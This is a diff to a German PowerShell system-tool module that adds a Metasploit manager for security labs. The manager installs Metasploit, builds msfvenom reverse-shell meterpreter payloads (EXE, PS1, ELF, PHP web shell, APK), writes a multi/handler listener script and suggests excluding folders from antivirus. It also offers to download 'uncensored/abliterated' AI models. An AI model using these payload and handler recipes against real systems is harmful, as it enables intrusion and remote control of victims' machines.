@@ -2818,6 +2818,9 @@ function Get-SysPilotKiActions {
         @{ Id='seclab'; Label='Security-Lab einrichten (Kali WSL + unzensiertes Modell)'; Risk='medium'; NeedsAdmin=$false
            Desc='Gefuehrtes Security-Lab: Kali Linux in WSL installieren/starten, unzensierte/abliterated/heretic GGUF-Modelle via HuggingFace-Suche laden, kurze Security-Einfuehrung + Rechtshinweise (nur eigene Systeme, autorisierte Tests).'
            Run={ Show-SysPilotSecLabSetup; 'Security-Lab-Setup beendet.' } }
+        @{ Id='metasploit'; Label='Metasploit-Manager (Install, msfconsole, msfvenom, Handler)'; Risk='medium'; NeedsAdmin=$false
+           Desc='Metasploit Framework unter Windows 11: offizieller Installer, Kali-WSL oder Docker; Status-Check, Installation, msfconsole-Start, msfvenom-Payload-Generator, Handler-RC-Generator, Cheat-Sheet/Guides. Nur autorisierte Tests auf eigene Systeme/Labs.'
+           Run={ Show-SysPilotMetasploitMenu; 'Metasploit-Manager beendet.' } }
         @{ Id='tv-setup'; Label='TV/Mobil-Setup (Android TV/Fire TV/Smartphone/Tablet: Debloat, Sideload, Apps)'; Risk='medium'; NeedsAdmin=$false
            Desc='ADB-Verbindung (IP/Pairing/Port 5555), CleanYourTV-aehnlicher Debloat via pm disable-user (reversibel + Backup), APK-Sideload, KodiRoll/VYPN/SquiffNet/StreamFlix-Katalog, Launcher, Fire-TV-Downloader-Codes, TroyPoint/F-Droid/Obtainium/Aurora/APKMirror-Quellen. Smartphone/Tablet: Android via ADB identisch; iOS nur ueber AltStore PAL/SideStore moeglich (Apple-Signatur 7 Tage, kein direktes APK).'
            Run={ Show-SysPilotTvSetup; 'TV/Mobil-Setup geoeffnet.' } }
@@ -12921,6 +12924,7 @@ function Show-SysPilotSecLabSetup {
             @{ Label = 'Kali starten (wsl -d kali-linux)';                     Color = 'Cyan';   Tag = 'kaliopen' }
             @{ Label = 'Unzensiertes Modell suchen + laden (abliterated/heretic/uncensored)'; Color = 'Magenta'; Tag = 'model' }
             @{ Label = 'KurzeSecurity-Einfuehrung + Rechts-Hinweise';          Color = 'Yellow'; Tag = 'guide' }
+            @{ Label = 'Metasploit-Manager (Install, Konsole, Payloads, Handler)'; Color = 'Magenta'; Tag = 'metasploit' }
             @{ Label = 'WSL-Verwaltung (alle Distros/Updates)';                Color = 'DarkGray'; Tag = 'wslmenu' }
             @{ Label = 'Zurueck';                                              Color = 'DarkGray'; Tag = 'back' }
         )
@@ -12969,6 +12973,245 @@ function Show-SysPilotSecLabSetup {
                 Read-SysPilotChoice 'Weiter mit Enter' | Out-Null
             }
             'wslmenu' { Show-SysPilotWslMenu }
+            'metasploit' { Show-SysPilotMetasploitMenu }
+        }
+    }
+}
+
+function Get-SysPilotMetasploitStatus {
+    <# Erkennt installierte Metasploit-Varianten: nativ (Win-Installer),
+       Kali-WSL, Docker-Image. #>
+    $st = @{ Native=$false; NativePath=''; Wsl=$false; WslPath=''; Docker=$false; DockerImg=$false }
+    $c = Get-Command msfconsole -ErrorAction SilentlyContinue
+    if ($c) { $st.Native=$true; $st.NativePath=$c.Source }
+    if (-not $st.Native) {
+        foreach ($p in @("$env:SystemDrive\metasploit-framework\msfconsole.bat","$env:ProgramFiles\metasploit-framework\msfconsole.bat")) {
+            if (Test-Path $p) { $st.Native=$true; $st.NativePath=$p; break }
+        }
+    }
+    $d = Get-Command wsl.exe -ErrorAction SilentlyContinue
+    if ($d) {
+        try { if (@(Get-SysPilotWslDistros) -contains 'kali-linux') {
+            $st.Wsl=$true
+            $which = (& wsl.exe -d kali-linux -u root -- which msfconsole 2>$null | Select-Object -First 1)
+            if ($which) { $st.WslPath=($which -join '').Trim() }
+        } } catch {}
+    }
+    if (Get-Command docker -ErrorAction SilentlyContinue) {
+        $st.Docker=$true
+        $st.DockerImg = $null -ne (& docker image inspect metasploitframework/metasploit-framework --format '{{.Id}}' 2>$null)
+    }
+    return $st
+}
+
+function Show-SysPilotMetasploitMenu {
+    <# Metasploit-Manager: Installation (Win-Installer / Kali-WSL / Docker),
+       msfconsole-Start, msfvenom-Generator, Handler-RC, Guides.
+       Nur fuer autorisierte/defensive Security-Arbeit (eigene Systeme,
+       CTF, Learning) - der Hinweis steht immer sichtbar. #>
+    $dlDir = Join-Path $env:LOCALAPPDATA 'SysPilot\metasploit'
+    if (-not (Test-Path $dlDir)) { New-Item -ItemType Directory -Path $dlDir -Force | Out-Null }
+    while ($true) {
+        $st = Get-SysPilotMetasploitStatus
+        Write-Host ""
+        Write-Host "  ========================================================" -ForegroundColor Cyan
+        Write-Host "           SYSPilot METASPLOIT-MANAGER" -ForegroundColor Cyan
+        Write-Host "  ========================================================" -ForegroundColor Cyan
+        Write-Host ("  Nativ (Win-Installer): {0} | Kali-WSL: {1}{2} | Docker: {3}{4}" -f `
+            $(if($st.Native){'INSTALLIERT'}else{'nein'}), `
+            $(if($st.Wsl){'vorh.'}else{'nein'}), $(if($st.WslPath){" ($($st.WslPath))"}else{''}), `
+            $(if($st.Docker){'vorh.'}else{'nein'}), $(if($st.DockerImg){' + Image' }else{''})) -ForegroundColor $(if($st.Native -or $st.WslPath -or $st.DockerImg){'Green'}else{'Yellow'})
+        Write-Host "  HINWEIS: Nur eigene Systeme/Labs, autorisierte Tests, CTF, Learning." -ForegroundColor DarkYellow
+        Write-Host "           Alles andere ist strafbar (StGB §202a/b, §303a/b; US: CFAA)." -ForegroundColor DarkYellow
+        Write-Host ""
+
+        $items = @(
+            @{ Label='Metasploit-Status im Detail';                          Color='DarkGray'; Tag='status' }
+            @{ Label='Installieren: offizieller Windows-Installer (rapid7.com)'; Color='Green';  Tag='win' }
+            @{ Label='Installieren: Kali-WSL (apt install metasploit-framework + msfdb init)'; Color='Green'; Tag='wsl' }
+            @{ Label='Installieren: Docker-Image metasploitframework/metasploit-framework';    Color='Green'; Tag='docker' }
+            @{ Label='msfconsole starten (bevorzugt installierte Variante)';  Color='Cyan';   Tag='start' }
+            @{ Label='msfvenom Payload-Generator (Payload bauen + Handler)'; Color='Magenta'; Tag='venom' }
+            @{ Label='Handler-Resource-Script erzeugen (handler.rc)';         Color='Magenta'; Tag='handler' }
+            @{ Label='Anleitungen & Cheat-Sheets (Rapid7-Doku, PDFs, GitHub)'; Color='Yellow'; Tag='links' }
+            @{ Label='Uebungsziele (Metasploitable, DVWA, TryHackMe, HTB)';   Color='Yellow'; Tag='lab' }
+            @{ Label='Zurueck';                                               Color='DarkGray'; Tag='back' }
+        )
+        $sel = Show-SysPilotArrowMenu -Items $items -Title 'Metasploit' -Footer 'Pfeiltasten, Enter = auswaehlen, Esc = zurueck'
+        if (-not $sel -or $sel -eq 'back') { return }
+        switch ($sel) {
+            'status' {
+                Write-Host "`n  --- Installations-Wege ---" -ForegroundColor Cyan
+                Write-Host "  Nativ: $(if($st.Native){$st.NativePath}else{'nicht gefunden (C:\metasploit-framework oder PATH)'})" -ForegroundColor White
+                Write-Host "  Kali-WSL: $(if($st.Wsl){"Kali vorhanden; msfconsole: $(if($st.WslPath){$st.WslPath}else{'NICHT installiert'})"}else{'keine kali-linux-Distribution'})" -ForegroundColor White
+                Write-Host "  Docker: $(if($st.Docker){"docker vorhanden; Image: $(if($st.DockerImg){'geladen'}else{'nicht geladen -> Menü Docker'})"}else{'kein docker'})" -ForegroundColor White
+                Write-Host "`n  Schnelltest: msfconsole --version bzw. in Kali 'msfdb status' (db_status)." -ForegroundColor DarkGray
+                Read-SysPilotChoice 'Weiter mit Enter' | Out-Null
+            }
+            'win' {
+                Write-Host "`n  == Offizieller Windows-Installer (Rapid7 Open Source) ==" -ForegroundColor Cyan
+                Write-Host "  1) Download: https://www.rapid7.com/products/metasploit/download/ (Open Source, gratis)" -ForegroundColor White
+                Write-Host "  2) 'Windows Installer' laden (~200 MB) und als Administrator ausfuehren" -ForegroundColor White
+                Write-Host "  3) Installationsordner standardmaessig C:\metasploit-framework - msfconsole.bat liegt darin" -ForegroundColor White
+                Write-Host "  4) ERSTES MAL: msfconsole starten - Module werden indexiert (dauert eine Weile)" -ForegroundColor White
+                Write-Host "  5) AV/Firewall: Windows-Defender/EDR koennen MSF als 'Hack-Tool' melden -" -ForegroundColor Yellow
+                Write-Host "     im eigenen Labor gewollt; ggf. Ordner excluden ODER WSL/Docker-Wege nutzen." -ForegroundColor Yellow
+                if (Confirm-SysPilot 'Download-Seite jetzt im Browser oeffnen?') { Start-Process 'https://www.rapid7.com/products/metasploit/download/' }
+                Read-SysPilotChoice 'Weiter mit Enter' | Out-Null
+            }
+            'wsl' {
+                if (-not (Get-Command wsl.exe -ErrorAction SilentlyContinue)) {
+                    Write-Host "  [!] WSL fehlt - erst 'wsl --install' als Admin (oder Security-Lab-Menue)." -ForegroundColor Red
+                } elseif (-not (@(Get-SysPilotWslDistros) -contains 'kali-linux')) {
+                    Write-Host "  Kali-linux nicht installiert - erst im Security-Lab-Menue installieren." -ForegroundColor Yellow
+                    if (Confirm-SysPilot 'Kali jetzt installieren (wsl --install -d kali-linux)?') {
+                        & wsl.exe --install -d kali-linux 2>&1 | Out-Host
+                    }
+                } else {
+                    Write-Host "`n  Installiere metasploit-framework in Kali-WSL (apt, ~500 MB, eigenes Fenster) ..." -ForegroundColor Cyan
+                    $bashCmd = 'apt-get update; DEBIAN_FRONTEND=noninteractive apt-get install -y metasploit-framework; msfdb init; echo === FERTIG ===; read'
+                    $wt = Get-Command wt.exe -ErrorAction SilentlyContinue
+                    if ($wt) { Start-Process wt.exe -ArgumentList "wsl.exe -d kali-linux -u root -- bash -c `"$bashCmd`"" }
+                    else     { Start-Process wsl.exe -ArgumentList '-d','kali-linux','-u','root','--','bash','-c',"`"$bashCmd`"" }
+                    Write-Host "  Nach Abschluss: Test via Menü 'Status' (msfconsole-Pfad) oder 'msfconsole starten'." -ForegroundColor DarkGray
+                }
+                Read-SysPilotChoice 'Weiter mit Enter' | Out-Null
+            }
+            'docker' {
+                if (-not (Get-Command docker -ErrorAction SilentlyContinue)) {
+                    Write-Host "  [!] Docker fehlt - Docker Desktop installieren oder anderen Weg waehlen." -ForegroundColor Red
+                } else {
+                    Write-Host "`n  Docker-Image pullen (~850 MB, laeuft im eigenen Fenster) ..." -ForegroundColor Cyan
+                    $wt = Get-Command wt.exe -ErrorAction SilentlyContinue
+                    $run = 'docker pull metasploitframework/metasploit-framework'
+                    if ($wt) { Start-Process wt.exe -ArgumentList $run } else { Start-Process powershell.exe -ArgumentList '-NoExit','-Command',"$run; echo FERTIG - Enter zum Schliessen; read" }
+                    Write-Host "  Start danach: docker run -it --rm metasploitframework/metasploit-framework ./msfconsole -q" -ForegroundColor DarkGray
+                    Write-Host "  (DB ist im Image bereits initialisiert.)" -ForegroundColor DarkGray
+                }
+                Read-SysPilotChoice 'Weiter mit Enter' | Out-Null
+            }
+            'start' {
+                $wt = Get-Command wt.exe -ErrorAction SilentlyContinue
+                if ($st.Native) {
+                    $bat = if ($st.NativePath -match '\.bat$') { $st.NativePath } else { 'msfconsole.bat' }
+                    if ($wt) { Start-Process wt.exe -ArgumentList "`"$bat`"" } else { Start-Process $bat }
+                    Write-Host "  -> msfconsole (nativ) gestartet. db_status pruefen!" -ForegroundColor Green
+                } elseif ($st.WslPath) {
+                    if ($wt) { Start-Process wt.exe -ArgumentList 'wsl','-d','kali-linux','-u','root','--','msfconsole' }
+                    else     { Start-Process wsl.exe -ArgumentList '-d','kali-linux','-u','root','--','msfconsole' }
+                    Write-Host "  -> msfconsole in Kali-WSL gestartet." -ForegroundColor Green
+                } elseif ($st.DockerImg) {
+                    if ($wt) { Start-Process wt.exe -ArgumentList 'docker','run','-it','--rm','metasploitframework/metasploit-framework','./msfconsole','-q' }
+                    else     { Start-Process docker -ArgumentList 'run','-it','--rm','metasploitframework/metasploit-framework','./msfconsole','-q' }
+                    Write-Host "  -> msfconsole im Docker-Container gestartet." -ForegroundColor Green
+                } else {
+                    Write-Host "  Keine funktionierende Installation gefunden - erst installieren (Menue oben)." -ForegroundColor Yellow
+                }
+                Read-SysPilotChoice 'Weiter mit Enter' | Out-Null
+            }
+            'venom' {
+                # --- msfvenom-Payload-Generator ---
+                $lanIp = '127.0.0.1'
+                try { $cand = @(Get-NetIPAddress -AddressFamily IPv4 -ErrorAction Stop | Where-Object { $_.IPAddress -notlike '127.*' -and $_.IPAddress -notlike '169.254.*' -and $_.PrefixOrigin -ne 'WellKnown' } | Select-Object -ExpandProperty IPAddress); if ($cand) { $lanIp = $cand[0] } } catch {}
+                $platItems = @(
+                    @{ Label='Windows EXE (x64 meterpreter)'; Tag=@{Plat='windows';Arch='x64';Fmt='exe';Ext='exe'} },
+                    @{ Label='Windows EXE (x86 meterpreter)'; Tag=@{Plat='windows';Arch='x86';Fmt='exe';Ext='exe'} },
+                    @{ Label='Windows PowerShell (.ps1)';      Tag=@{Plat='windows';Arch='x64';Fmt='psh';Ext='ps1'} },
+                    @{ Label='Linux ELF';                       Tag=@{Plat='linux';Arch='x64';Fmt='elf';Ext='elf'} },
+                    @{ Label='PHP Web-Shell (raw)';            Tag=@{Plat='php';Arch='';Fmt='raw';Ext='php'} },
+                    @{ Label='Android APK';                     Tag=@{Plat='android';Arch='';Fmt='apk';Ext='apk'} }
+                )
+                $platMenu = foreach ($p in $platItems) { @{ Label=$p.Label; Color='White'; Tag=$p.Tag } }
+                $plat = Show-SysPilotArrowMenu -Items $platMenu -Title 'Payload-Typ waehlen' -Footer 'Enter = waehlen, Esc = abbruch'
+                if ($null -eq $plat) { continue }
+                $stage = Show-SysPilotArrowMenu -Items @(
+                    @{ Label='Staged  (meterpreter/reverse_tcp - kleiner Stager, Handler noetig)'; Color='Cyan'; Tag='staged' },
+                    @{ Label='Stageless (meterpreter_reverse_tcp - komplett, robuster)';        Color='Cyan'; Tag='stageless' }
+                ) -Title 'Payload-Variante' -Footer 'Enter = waehlen, Esc = abbruch'
+                if ($null -eq $stage) { continue }
+                $lhost = Read-SysPilotInput "LHOST (Deine IP, LAN='$lanIp', oeffentlich=deine WAN-IP):" $lanIp 'msfvenom'
+                if (-not $lhost) { continue }
+                $lport = Read-SysPilotInput 'LPORT (Empfehlung 4444):' '4444' 'msfvenom'
+                if (-not $lport -or $lport -notmatch '^\d+$') { $lport='4444' }
+                $outName = Read-SysPilotInput "Ausgabedatei (im msf-Arbeitsordner, z.B. shell.$($plat.Ext)):" "shell.$($plat.Ext)" 'msfvenom'
+                if (-not $outName) { $outName = "shell.$($plat.Ext)" }
+                $payload = "$($plat.Plat)/meterpreter$(if($stage -eq 'stageless'){'_'}else{'/'})reverse_tcp"
+                if ($plat.Plat -eq 'php') { $payload = 'php/meterpreter_reverse_tcp' }
+                $venomArgs = @('-p', $payload)
+                if ($plat.Arch) { $venomArgs += @('-a', $plat.Arch, '--platform', $plat.Plat) }
+                $venomArgs += @("LHOST=$lhost", "LPORT=$lport", '-f', $plat.Fmt, '-o', $outName)
+                $venom = 'msfvenom ' + ($venomArgs -join ' ')
+                Write-Host "`n  === msfvenom-Befehl ===" -ForegroundColor Cyan
+                Write-Host "  $venom" -ForegroundColor Green
+                try { $venom | Set-Clipboard; Write-Host '  (in Zwischenablage)' -ForegroundColor DarkGray } catch {}
+                Write-Host "`n  Ausfuehren in: Kali-WSL: wsl -d kali-linux -- msfvenom ... | nativ: msfvenom ..." -ForegroundColor DarkGray
+                $doRun = Show-SysPilotArrowMenu -Items @(
+                    @{ Label="In Kali-WSL ausfuehren (wsl -d kali-linux -- $venom)"; Color='Green'; Tag='runwsl' },
+                    @{ Label='Nur Befehl behalten'; Color='DarkGray'; Tag='keep' },
+                    @{ Label='Zurueck'; Color='DarkGray'; Tag='back' }
+                ) -Title 'Aktion' -Footer 'Enter = Aktion, Esc = zurueck'
+                if ($doRun -eq 'runwsl') {
+                    if ($st.Wsl) {
+                        $wt = Get-Command wt.exe -ErrorAction SilentlyContinue
+                        $wslArgs = @('-d','kali-linux','--','msfvenom') + $venomArgs
+                        if ($wt) { Start-Process wt.exe -ArgumentList ('wsl.exe ' + ($wslArgs -join ' ')) }
+                        else     { Start-Process wsl.exe -ArgumentList $wslArgs }
+                        Write-Host "  -> msfvenom laeuft in Kali-WSL (Output landet im WSL-Home, z.B. ~/shell.$($plat.Ext))." -ForegroundColor Green
+                    } else { Write-Host "  [!] Kein Kali-WSL - Befehl manuell ausfuehren." -ForegroundColor Yellow }
+                }
+                Read-SysPilotChoice 'Weiter mit Enter' | Out-Null
+            }
+            'handler' {
+                $lanIp = '127.0.0.1'
+                try { $cand = @(Get-NetIPAddress -AddressFamily IPv4 -ErrorAction Stop | Where-Object { $_.IPAddress -notlike '127.*' -and $_.IPAddress -notlike '169.254.*' -and $_.PrefixOrigin -ne 'WellKnown' } | Select-Object -ExpandProperty IPAddress); if ($cand) { $lanIp = $cand[0] } } catch {}
+                $pay = Read-SysPilotInput 'PAYLOAD (z.B. windows/x64/meterpreter/reverse_tcp):' 'windows/x64/meterpreter/reverse_tcp' 'Handler'
+                if (-not $pay) { continue }
+                $lhost = Read-SysPilotInput "LHOST (Deine IP, LAN='$lanIp'):" $lanIp 'Handler'
+                if (-not $lhost) { continue }
+                $lport = Read-SysPilotInput 'LPORT:' '4444' 'Handler'
+                if (-not $lport -or $lport -notmatch '^\d+$') { $lport='4444' }
+                $rc = @"
+use exploit/multi/handler
+set PAYLOAD $pay
+set LHOST $lhost
+set LPORT $lport
+exploit -j -z
+"@
+                $rcPath = Join-Path $dlDir 'handler.rc'
+                Set-Content -Path $rcPath -Value $rc -Encoding ASCII
+                Write-Host "`n  handler.rc geschrieben: $rcPath" -ForegroundColor Green
+                Write-Host $rc -ForegroundColor DarkGray
+                try { $rc | Set-Clipboard; Write-Host '  (Inhalt in Zwischenablage)' -ForegroundColor DarkGray } catch {}
+                Write-Host "  Starten: msfconsole -r handler.rc  (Payload muss exakt zu msfvenom passen!)" -ForegroundColor DarkGray
+                Read-SysPilotChoice 'Weiter mit Enter' | Out-Null
+            }
+            'links' {
+                $links = @(
+                    @{ Label='Rapid7 Docs: Installing the Metasploit Framework'; Url='https://docs.rapid7.com/metasploit/installing-the-metasploit-framework/' },
+                    @{ Label='Rapid7 Docs: msfconsole / Framework-Ueberblick';          Url='https://docs.rapid7.com/metasploit/msf-overview/' },
+                    @{ Label='Download-Seite (Windows-Installer Open Source)';           Url='https://www.rapid7.com/products/metasploit/download/' },
+                    @{ Label='GitHub: rapid7/metasploit-framework';                     Url='https://github.com/rapid7/metasploit-framework' },
+                    @{ Label='Kali-Doku: Metasploit starten (msfdb init)';              Url='https://www.kali.org/docs/tools/starting-metasploit-framework-in-kali/' },
+                    @{ Label='PDF: Metasploit Cheat Sheet 2026 (MSF 6.5, 10 Seiten)';   Url='https://passitexams.com/wp-content/uploads/2026/08/Metasploit-Cheat-Sheet-2026-PDF.pdf' },
+                    @{ Label='PDF: The Easiest Metasploit Guide Youll Ever Read';      Url='https://www.exploit-db.com/docs/english/44040-the-easiest-metasploit-guide-you%E2%80%99ll-ever-read.pdf' },
+                    @{ Label='PDF: Metasploit 5.0 for Beginners (Buchkapitel)';         Url='https://dl.icdst.org/pdfs/files4/7e348dc54ee37b561864df290f04a24d.pdf' },
+                    @{ Label='PDF: msfvenom Payload-Generierung (Handout)';             Url='https://www.arifbutt.me/wp-content/uploads/2025/04/Handout-2.6-Generating-your-own-Payloads.pdf' }
+                )
+                $lm = foreach ($l in $links) { @{ Label=$l.Label; Color='Cyan'; Tag=$l.Url } }
+                $lm += @{ Label='Zurueck'; Color='DarkGray'; Tag=$null }
+                $u = Show-SysPilotArrowMenu -Items $lm -Title 'Metasploit-Anleitungen' -Footer 'Enter = im Browser oeffnen, Esc = zurueck'
+                if ($u) { Start-Process $u }
+            }
+            'lab' {
+                Write-Host "`n  == Uebungsziele (legal!) ==" -ForegroundColor Cyan
+                Write-Host "  1) Metasploitable2/3 - absichtlich verwundbare Ubuntu-VM (SourceForge)" -ForegroundColor White
+                Write-Host "     -> klassisches MSF-Ziel: vsftpd, vsadmin, samba, unrealircd" -ForegroundColor DarkGray
+                Write-Host "  2) DVWA - Web-Labs (Docker: docker run -p 80:80 vulnerables/web-dvwa)" -ForegroundColor White
+                Write-Host "  3) OWASP Juice Shop - modernere Web-App" -ForegroundColor White
+                Write-Host "  4) TryHackMe / HackTheBox - gefuehrte Raenge mitlegalen Zielen" -ForegroundColor White
+                Write-Host "`n  Tipp: erst im eigenen Netz/VM ueben, bevor externe Range." -ForegroundColor DarkGray
+                Read-SysPilotChoice 'Weiter mit Enter' | Out-Null
+            }
         }
     }
 }
@@ -16831,6 +17074,7 @@ Export-ModuleMember -Function `
     Get-SysPilotKnowledgeConfig, Set-SysPilotKnowledgeConfig, Sync-SysPilotKnowledge, `
     Show-SysPilotKnowledgeMenu, Show-SysPilotKnowledgeJoinWizard, Show-SysPilotKnowledgeOwnerSetup, `
     Get-SysPilotPromptBibliothek, Show-SysPilotPromptBibliothek, `
+    Get-SysPilotMetasploitStatus, Show-SysPilotMetasploitMenu, `
     ConvertTo-SysPilotGithubRepo, Invoke-SysPilotGithubApi, Get-SysPilotKnowledgeOwnFileName, `
     Get-SysPilotHerbertInterests, Set-SysPilotHerbertInterests, Get-SysPilotHerbertInterestTopics, Show-SysPilotHerbertInterestsSetup, `
     Get-SysPilotHerbertApiStatus, Start-SysPilotHerbertApi, Stop-SysPilotHerbertApi, `
